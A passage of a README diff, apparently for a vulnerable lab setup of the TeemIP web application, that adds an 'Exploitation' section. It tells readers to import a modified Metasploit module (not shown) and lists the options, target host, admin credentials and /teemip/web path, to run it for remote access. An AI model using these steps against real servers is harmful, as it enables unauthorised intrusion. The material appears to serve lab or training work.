@@ -78,3 +78,18 @@ Reboot the machine using `sudo reboot`.
 
 After the reboot, navigate to the server's IP address and do the graphical installation.
 
+### Exploitation
+
+To gain remote access to the server, users will need to import a modified Metasploit module. The modified Metasploit module can be found here.
+
+When imported, set these following options.
+
+```
+SET RHOSTS <remote server ip>
+SET username <admin username>
+SET password <admin password>
+SET TARGETURI /teemip/web
+exploit
+```
+
+![image](https://user-images.githubusercontent.com/54722625/164992953-f5988568-18e0-44c3-874a-6b7a4c269ed9.png)
